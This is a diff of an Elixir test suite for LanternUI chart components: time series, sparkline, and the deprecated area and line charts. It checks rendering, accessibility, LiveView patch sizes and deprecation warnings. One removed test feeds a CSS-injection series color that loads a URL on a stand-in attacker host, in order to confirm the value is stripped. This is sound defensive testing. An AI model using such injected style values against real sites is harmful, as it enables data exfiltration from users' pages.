+             ]
 
-      assert html =~ "Average"
-      assert html =~ "12"
-      assert html =~ "<tfoot>"
-      refute html =~ ~r/NaN|Infinity|nan|inf/
+      assert labels.(["2026-12-01T09:05:00+01:00"]) == ["Dec 1, 08:05"]
+      assert labels.([2, 1.5]) == ["1.50", "2"]
+      assert labels.(["10 kg", "5 kg"]) == ["10 kg", "5 kg"]
     end
 
-    test "visible raw data disclosure is opt-in" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "visible-data",
-          data_table: :disclosure,
-          series: [%{id: "a", label: "A", points: [%{x: "Jan", y: 2}]}]
-        )
-
-      assert html =~ "View chart data"
-      assert html =~ "lui-time-series-chart__table-details"
-      refute html =~ "lui-sr-only"
+    test "points in any order, and only the first of two at one x" do
+      points = [%{x: 2, y: 20}, %{x: 1, y: 10}, %{x: 2, y: 99}]
+      assert text(chart(series: [%{points: points}]), "td") == ["10", "20"]
     end
 
-    test "chart SSR keeps a uniform aspect ratio and accepts a caller width and height" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "sized",
-          width: 480,
-          height: 300,
-          series: [%{id: "a", label: "A", points: [%{x: "Jan", y: 2}]}]
-        )
-
-      assert html =~ ~s(viewBox="0 0 480 300")
-      assert html =~ ~s(preserveAspectRatio="xMinYMin meet")
-      assert html =~ ~s(style="--lui-chart-height:300px")
-      refute html =~ ~s(preserveAspectRatio="none")
+    test "points that cannot be drawn are left out" do
+      points = [%{x: 1, y: 1}, %{x: nil, y: 1}, %{x: 2, y: "a"}, %{x: 3}, nil]
+      assert text(chart(series: [%{points: points}]), "td") == ["1"]
     end
 
-    test "single point has a marker and auto baseline keeps a flat value range visible" do
-      point = [%{id: "value", label: "Value", points: [%{x: "Jan", y: 5_000}]}]
-      zero = render_component(&LanternUI.Charts.time_series_chart/1, id: "zero", series: point)
+    test "but not two kinds of x" do
+      series = [%{points: [%{x: 1, y: 1}, %{x: "Asia", y: 1}]}]
 
-      auto =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "auto",
-          series: point,
-          baseline: :auto
-        )
-
-      bounded =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "bounded",
-          series: point,
-          y_min: 4_000
-        )
-
-      assert auto =~ "lui-time-series-chart__point"
-      assert zero =~ ~s(class="lui-time-series-chart__zero")
-      refute auto =~ ~s(class="lui-time-series-chart__zero")
-      assert auto =~ ~r/>\s*4700\s*</
-      assert bounded =~ ~r/>\s*4000\s*</
+      assert_raise ArgumentError, ~r/mixed: numbers, category strings/, fn ->
+        chart(series: series)
+      end
     end
 
-    test "missing x keys break a path instead of connecting across the gap" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "sparse",
-          series: [
-            %{id: "a", label: "Sparse", points: [%{x: 1, y: 2}, %{x: 3, y: 4}]},
-            %{id: "b", label: "Complete", points: [%{x: 1, y: 1}, %{x: 2, y: 2}, %{x: 3, y: 3}]}
-          ]
-        )
-
-      assert length(Regex.scan(~r/class="lui-time-series-chart__line"/, html)) == 3
-    end
-
-    test "invalid points render a deterministic empty state" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "invalid",
-          series: [%{id: "a", label: "Invalid", points: [%{x: nil, y: 1}, %{x: 2, y: :bad}]}]
-        )
-
-      assert html =~ "No data"
-      refute html =~ "<svg"
-    end
-
-    test "heterogeneous x domains raise a clear error instead of hiding data" do
-      assert_raise ArgumentError,
-                   ~r/homogeneous x domain.*mixed domains: numbers, category strings/,
-                   fn ->
-                     render_component(&LanternUI.Charts.time_series_chart/1,
-                       id: "mixed",
-                       series: [
-                         %{id: "a", label: "Numbers", points: [%{x: 1, y: 2}]},
-                         %{id: "b", label: "Categories", points: [%{x: "Apr", y: 3}]}
-                       ]
-                     )
-                   end
-    end
-
-    test "Date and DateTime x values use the same Unix epoch" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "same-instant",
-          series: [
-            %{id: "date", label: "Date", points: [%{x: ~D[1970-01-01], y: 1}]},
-            %{id: "datetime", label: "DateTime", points: [%{x: ~U[1970-01-01 00:00:00Z], y: 2}]},
-            %{
-              id: "naive-datetime",
-              label: "NaiveDateTime",
-              points: [%{x: ~N[1970-01-01 00:00:00], y: 3}]
-            }
-          ]
-        )
-
-      x_coordinates =
-        Regex.scan(~r/<path d="M([^,]+),/, html, capture: :all_but_first)
-        |> List.flatten()
-
-      assert x_coordinates == ["496.0", "496.0", "496.0"]
-    end
-
-    test "stacked area omits empty sign bands so the zero line stays visible" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "positive-stack",
-          type: :stacked_area,
-          series: [%{id: "a", label: "Positive", points: [%{x: "Apr", y: 2}, %{x: "May", y: 4}]}]
-        )
-
-      assert length(Regex.scan(~r/class="lui-time-series-chart__area"/, html)) == 1
-      assert length(Regex.scan(~r/class="lui-time-series-chart__zero"/, html)) == 1
-      refute html =~ "lui-time-series-chart__line"
-    end
-
-    test "an all-zero stacked area still renders its valid data and zero axis" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "zero-stack",
-          type: :stacked_area,
-          series: [%{id: "a", label: "Zero", points: [%{x: "Apr", y: 0}, %{x: "May", y: 0}]}]
-        )
-
-      assert html =~ "<svg"
-      assert html =~ "lui-time-series-chart__zero"
-      refute html =~ "lui-time-series-chart__area"
-      refute html =~ "No data"
-    end
-
-    test "single-series sign keeps the caller color and adds a dashed negative cue" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "signed-custom-color",
-          series: [
-            %{
-              id: "custom",
-              label: "Custom",
-              color: "var(--lantern-chart-1)",
-              points: [%{x: "Apr", y: -2}, %{x: "May", y: 2}]
-            }
-          ]
-        )
-
-      assert String.contains?(html, "--lui-series-color:var(--lantern-chart-1)")
-      assert String.contains?(html, "stroke-dasharray=\"4 2\"")
-      assert html =~ "lui-time-series-chart__gain-negative"
-      refute html =~ "var(--lantern-success)"
-      refute html =~ "var(--lantern-danger)"
-    end
-
-    test "single-series sign keeps semantic colors when no custom color is supplied" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "signed-default-color",
-          series: [%{id: "a", label: "A", points: [%{x: 1, y: -2}, %{x: 2, y: 2}]}]
-        )
-
-      assert html =~ "--lui-series-color:var(--lantern-success)"
-      assert html =~ "--lui-series-color:var(--lantern-danger)"
-      assert html =~ "stroke-dasharray=\"4 2\""
-    end
-
-    test "series colors accept only a single CSS custom-property reference" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "unsafe-series-color",
-          type: :points,
-          series: [
-            %{
-              id: "a",
-              label: "A",
-              color: "var(--x);background:url(https://attacker.example/?data=...) ",
-              points: [%{x: 1, y: 2}]
-            }
-          ]
-        )
-
-      assert html =~ "--lui-series-color:var(--lantern-chart-1,"
-      refute html =~ "attacker.example"
-      refute html =~ "background:url"
-    end
-
-    test "horizontal orientation does not rotate line-chart annotations" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "vertical-line-annotation",
-          type: :line,
+    test "the atoms and names of 0.12" do
+      doc =
+        chart(
+          id: "c",
+          series: @two,
+          type: :grouped_bar,
           orientation: :horizontal,
-          series: [
-            %{
-              id: "a",
-              label: "A",
-              points: [%{x: "Apr", y: 1}, %{x: "May", y: 2}, %{x: "Jun", y: 3}]
-            }
-          ],
-          annotations: [%{id: "launch", x: "May", label: "Launch"}]
+          data_table: :disclosure
         )
 
-      assert String.contains?(html, "x1=\"496.0\" x2=\"496.0\"")
-      assert html =~ "Launch"
+      assert at(doc, "#c", "data-type") == ["bar"]
+      assert plot(doc, "aria-orientation") == "vertical"
+      assert [_] = Floki.find(doc, "details")
+
+      for name <- [:select_event, :hover_event],
+          do: :persistent_term.erase({LanternUI.Deprecated, name})
+
+      log =
+        capture_log(fn ->
+          doc = chart(id: "c", series: @two, rest: %{select_event: "open", hover_event: "look"})
+          assert at(doc, "#c", "data-on-select") == ["open"]
+          assert at(doc, "#c", "data-on-hover") == ["look"]
+          assert at(doc, "#c", "select_event") == []
+        end)
+
+      assert log =~ "use on_select on <.time_series_chart>"
+      assert log =~ "use on_hover on <.time_series_chart>"
     end
 
-    test "the points mode renders glyphs without connecting paths" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "points",
-          type: :points,
-          series: [%{id: "a", label: "A", points: [%{x: 1, y: -1}, %{x: 2, y: 2}]}]
-        )
+    for {name, %{attrs: attrs}} <- Charts.__components__(),
+        %{required: false, type: type, name: attr} <- attrs,
+        type != :global do
+      test "#{name} renders with #{attr}={nil}" do
+        slot = [%{__slot__: :inner_block, inner_block: fn _, _ -> "Chart" end}]
+        points = [%{x: "2026-12-01", y: 1, date: "2026-12-01", value: 1, time: "2026-12-01"}]
 
-      assert html =~ "lui-time-series-chart__point"
-      refute html =~ "lui-time-series-chart__line"
-    end
+        series =
+          case unquote(name) do
+            :sparkline -> [1, 2]
+            :area_chart -> points
+            _ -> [%{label: "A", points: points}, %{label: "B", points: points}]
+          end
 
-    test "diverging stacked area closes every series band and includes both signs" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "stacked-area",
-          type: :stacked_area,
-          curve: :cardinal,
-          series: [
-            %{
-              id: "a",
-              label: "A",
-              points: [%{x: "Apr", y: 5}, %{x: "May", y: -3}, %{x: "Jun", y: 4}]
-            },
-            %{id: "b", label: "B", points: [%{x: "Apr", y: -2}, %{x: "Jun", y: -6}]}
-          ]
-        )
+        base =
+          if unquote(name) == :chart_card,
+            do: %{title: "Title", inner_block: slot},
+            else: %{series: series, aria_label: "Name"}
 
-      bands =
-        Regex.scan(~r/<path d="([^"]+)" class="lui-time-series-chart__area"/, html,
-          capture: :all_but_first
-        )
-
-      assert length(bands) == 4
-
-      assert Enum.all?(bands, fn [d] ->
-               String.ends_with?(d, "Z") and not Regex.match?(~r/NaN|Infinity/, d)
-             end)
-
-      assert html =~ ">\n        -"
-      assert html =~ ">\n        0\n"
-      assert html =~ " >\n        5\n" or html =~ ">\n        5\n"
-    end
-
-    test "stacked area and bar interaction markers use their visible stack coordinates" do
-      series = [
-        %{id: "a", label: "A", points: [%{x: "Apr", y: 10}]},
-        %{id: "b", label: "B", points: [%{x: "Apr", y: 20}]}
-      ]
-
-      for type <- [:stacked_area, :stacked_bar] do
-        html =
-          render_component(&LanternUI.Charts.time_series_chart/1,
-            id: "stacked-hover-#{type}",
-            type: type,
-            series: series
-          )
-
-        [encoded] =
-          html
-          |> Floki.parse_fragment!()
-          |> Floki.attribute("#stacked-hover-#{type}", "data-interaction")
-
-        [point] = Jason.decode!(encoded)
-        [first, second] = point["positions"]
-
-        assert first["x"] == second["x"]
-        assert first["y"] != second["y"]
-        assert second["y"] < first["y"]
+        capture_log(fn ->
+          for more <- variations(unquote(name)) do
+            assigns = base |> Map.merge(more) |> Map.put(unquote(attr), nil)
+            html = render_component(Function.capture(Charts, unquote(name), 1), assigns)
+            assert html =~ "<" or assigns.series == nil
+          end
+        end)
       end
-    end
-
-    test "single-series area splits its fill at interpolated and explicit zero crossings" do
-      for {id, values} <- [{"interpolated", [-3, 3]}, {"explicit", [-3, 0, 3]}] do
-        points =
-          values
-          |> Enum.with_index()
-          |> Enum.map(fn {y, index} -> %{x: "Month #{index}", y: y} end)
-
-        html =
-          render_component(&LanternUI.Charts.time_series_chart/1,
-            id: "crossing-area-#{id}",
-            type: :area,
-            series: [%{id: "gain", label: "Gain", points: points}]
-          )
-
-        assert html =~ "lui-time-series-chart__gain-negative"
-        assert html =~ "lui-time-series-chart__gain-positive"
-
-        areas =
-          Regex.scan(~r/<path d="([^"]+)" class="lui-time-series-chart__area"/, html,
-            capture: :all_but_first
-          )
-
-        assert length(areas) == 2
-
-        assert Enum.all?(areas, fn [d] ->
-                 String.ends_with?(d, "Z") and not Regex.match?(~r/NaN|Infinity/, d)
-               end)
-      end
-    end
-
-    test "grouped and stacked bars support both orientations with finite geometry" do
-      series = [
-        %{id: "a", label: "A", points: [%{x: "Apr", y: 5}, %{x: "May", y: -3}]},
-        %{id: "b", label: "B", points: [%{x: "Apr", y: -2}, %{x: "Jun", y: 4}]}
-      ]
-
-      for {type, orientation} <- [
-            grouped_bar: :vertical,
-            stacked_bar: :vertical,
-            grouped_bar: :horizontal
-          ] do
-        html =
-          render_component(&LanternUI.Charts.time_series_chart/1,
-            id: "bars-#{type}-#{orientation}",
-            type: type,
-            orientation: orientation,
-            series: series
-          )
-
-        assert html =~ "lui-time-series-chart__bar"
-        assert html =~ "lui-time-series-chart__zero"
-        refute html =~ ~r/NaN|Infinity|nan|inf/
-      end
-    end
-
-    test "bar variants omit the hover crosshair in either orientation" do
-      series = [%{id: "a", label: "A", points: [%{x: "Apr", y: 4}]}]
-
-      for type <- [:bar, :stacked_bar, :grouped_bar], orientation <- [:vertical, :horizontal] do
-        html =
-          render_component(&LanternUI.Charts.time_series_chart/1,
-            id: "#{type}-#{orientation}-no-crosshair",
-            type: type,
-            orientation: orientation,
-            series: series
-          )
-
-        assert Floki.find(Floki.parse_fragment!(html), ~s([data-part="crosshair"])) == []
-      end
-
-      for type <- [:line, :area, :points] do
-        html =
-          render_component(&LanternUI.Charts.time_series_chart/1,
-            id: "#{type}-with-crosshair",
-            type: type,
-            series: series
-          )
-
-        assert length(Floki.find(Floki.parse_fragment!(html), ~s([data-part="crosshair"]))) == 1
-      end
-    end
-
-    test "comparison paths and annotations align to primary x keys" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "comparison",
-          series: [%{id: "a", label: "Current", points: [%{x: "Apr", y: 2}, %{x: "May", y: 5}]}],
-          comparison: [
-            %{id: "a", label: "Previous", points: [%{x: "Apr", y: 1}, %{x: "May", y: 3}]}
-          ],
-          annotations: [%{id: "launch", x: "May", label: "Launch", tone: :warning}]
-        )
-
-      assert html =~ "lui-time-series-chart__comparison"
-      assert html =~ "stroke-dasharray"
-      assert html =~ "lui-time-series-chart__annotation"
-      assert html =~ "Launch"
-      assert html =~ "tone-warning"
-      assert html =~ "Current: 2"
-      assert html =~ "Previous: 1"
-    end
-
-    test "selection values keep comparison values under a distinct key" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "comparison-selection",
-          select_event: "select_date",
-          series: [%{id: "collection", label: "Current", points: [%{x: ~D[2026-01-01], y: 10}]}],
-          comparison: [
-            %{id: "collection", label: "Previous", points: [%{x: ~D[2026-01-01], y: 7}]}
-          ]
-        )
-
-      root = html |> Floki.parse_fragment!() |> Floki.find("#comparison-selection") |> hd()
-      ids = root |> Floki.attribute("data-series-id") |> hd() |> Jason.decode!()
-      interaction = root |> Floki.attribute("data-interaction") |> hd() |> Jason.decode!()
-
-      assert ids == ["collection", "comparison:collection:1"]
-      assert hd(interaction)["raw_values"] == [10, 7]
-      assert hd(interaction)["x_value"] == "2026-01-01"
-    end
-
-    test "comparison-only x keys do not extend the primary axis" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "comparison-extra-key",
-          series: [
-            %{id: "current", label: "Current", points: [%{x: "Apr", y: 2}, %{x: "May", y: 5}]}
-          ],
-          comparison: [
-            %{
-              id: "previous",
-              label: "Previous",
-              points: [%{x: "Apr", y: 1}, %{x: "May", y: 3}, %{x: "Jun", y: 4}]
-            }
-          ]
-        )
-
-      assert html =~ "Apr"
-      assert html =~ "May"
-      refute html =~ "Jun"
     end
   end
 
-  describe "area_chart smoothing and axis labels" do
-    @monthly [
-      %{date: "2025-10-01", value: 0},
-      %{date: "2025-11-01", value: 0},
-      %{date: "2025-12-01", value: 5},
-      %{date: "2026-01-01", value: 0}
-    ]
+  defp variations(:time_series_chart),
+    do: [%{}, %{type: "bar", data_table: "disclosure"}, %{variant: "hero"}]
 
-    defp line_path(html) do
-      [_, d] = Regex.run(~r/<path\s+d="([^"]+)"\s+fill="none"/, html)
-      d
+  defp variations(_), do: [%{}]
+
+  describe "patches" do
+    # The size of what LiveView sends for `change`, after a first render of `assigns`.
+    defp patch(assigns, change) do
+      alias Phoenix.LiveView.{Diff, Rendered, Socket}
+
+      html = fn assigns, changed ->
+        assigns = Map.put(assigns, :__changed__, changed)
+
+        %Rendered{} =
+          ~H|<.time_series_chart id="c" type={@type} height={@height} series={@series} />|
+      end
+
+      {_, prints, components} =
+        Diff.render(
+          %Socket{},
+          html.(assigns, nil),
+          Diff.new_fingerprints(),
+          Diff.new_components()
+        )
+
+      changed = Map.new(change, fn {key, _} -> {key, true} end)
+
+      {diff, _, _} =
+        Diff.render(%Socket{}, html.(Map.merge(assigns, change), changed), prints, components)
+
+      diff |> inspect(limit: :infinity, printable_limit: :infinity) |> byte_size()
     end
 
-    defp x_tick_anchors(html) do
-      ~r/<text[^>]*y="\d+"[^>]*text-anchor="(\w+)"[^>]*>\s*[A-Z][a-z]{2}/
-      |> Regex.scan(html)
-      |> Enum.map(&List.last/1)
+    test "send what changed, and not the values again" do
+      assigns = %{type: "line", height: 200, series: by_day(365)}
+      assert patch(assigns, %{type: "area"}) < 200
+      assert patch(assigns, %{height: 300}) < 200
+      assert patch(assigns, %{series: by_day(364)}) > 5000
     end
 
-    test "smooths the line by default" do
-      assert line_path(area(@monthly)) =~ "C"
+    test "a chart without an id gets one" do
+      [id] = [series: @two] |> chart() |> at("div[phx-hook]", "id")
+      assert id =~ "chart"
+    end
+  end
+
+  describe "sparkline" do
+    test "is the shape of the numbers, with a dot on the last" do
+      doc =
+        render(&Charts.sparkline/1,
+          series: [1, 3, nil, 2],
+          height: 20,
+          class: "wide",
+          rest: %{style: "color: red"}
+        )
+
+      assert [{"svg", _, _}] = doc
+      assert at(doc, ".lui-sparkline", "height") == ["20"]
+      assert at(doc, ".lui-sparkline", "class") == ["lui-sparkline wide"]
+      assert at(doc, ".lui-sparkline", "style") == ["color: red"]
+      assert ["M-200 10000V9000H0C" <> _] = at(doc, "path", "d")
+      assert at(doc, "circle", "cy") == ["50.0%"]
     end
 
-    test "smooth={false} draws straight segments, so empty months stay flat" do
-      d = line_path(area(@monthly, smooth: false))
+    test "is hidden from screen readers until it has a name" do
+      doc = render(&Charts.sparkline/1, series: [1, 2])
+      assert at(doc, ".lui-sparkline", "aria-hidden") == ["true"]
+      assert at(doc, ".lui-sparkline", "role") == []
 
-      refute d =~ "C"
-      assert d =~ "L"
+      doc = render(&Charts.sparkline/1, series: [1, 2], aria_label: "Rising")
+      assert at(doc, ".lui-sparkline", "aria-hidden") == []
+      assert at(doc, ".lui-sparkline", "role") == ["img"]
+      assert at(doc, ".lui-sparkline", "aria-label") == ["Rising"]
     end
 
-    test "the first and last x labels anchor inward so they cannot clip" do
-      assert ["start" | rest] = x_tick_anchors(area(@monthly))
-      assert List.last(rest) == "end"
+    test "is a flat line for one number, and nothing for none" do
+      doc = render(&Charts.sparkline/1, series: [5])
+      assert at(doc, "circle", "cy") == ["50.0%"]
+      assert render(&Charts.sparkline/1, series: []) == []
+    end
+  end
+
+  describe "the deprecated charts draw a time_series_chart" do
+    setup do
+      for name <- [:area_chart, :line_chart],
+          do: :persistent_term.erase({LanternUI.Deprecated, name})
+
+      :ok
+    end
+
+    test "area_chart" do
+      series =
+        for {day, y} <- [{1, 5}, {2, 6}, {9, 7}, {10, 8}],
+            do: %{date: Date.new!(2026, 12, day), value: y}
+
+      log =
+        capture_log(fn ->
+          doc =
+            render(Function.capture(Charts, :area_chart, 1),
+              id: "a",
+              series: series,
+              gap_after_days: 3,
+              smooth: false,
+              zero_baseline: false
+            )
+
+          assert at(doc, "#a", "data-type") == ["area"]
+          assert length(Floki.find(doc, part("line"))) == 2
+          assert hd(text(doc, part("y-tick"))) == "5"
+
+          doc = render(Function.capture(Charts, :area_chart, 1), id: "a", series: series)
+          assert [d] = at(doc, part("line"), "d")
+          assert d =~ "C"
+          assert hd(text(doc, part("y-tick"))) == "0"
+        end)
+
+      assert log =~ ~s|use <.time_series_chart type="area"> instead|
+    end
+
+    test "line_chart" do
+      points = [{~U[2026-12-01 14:00:00Z], 1}, %{"time" => "2026-12-01T15:00:00Z", "value" => 2}]
+
+      log =
+        capture_log(fn ->
+          doc =
+            render(Function.capture(Charts, :line_chart, 1),
+              series: [%{label: "web", color: "#f00", points: points}]
+            )
+
+          assert text(doc, "tbody tr") == ["Dec 1, 14:00 1", "Dec 1, 15:00 2"]
+          assert style(doc, part("series"), "--lui-series-color") == ["#f00"]
+        end)
+
+      assert log =~ "use <.time_series_chart> instead"
     end
   end
 end
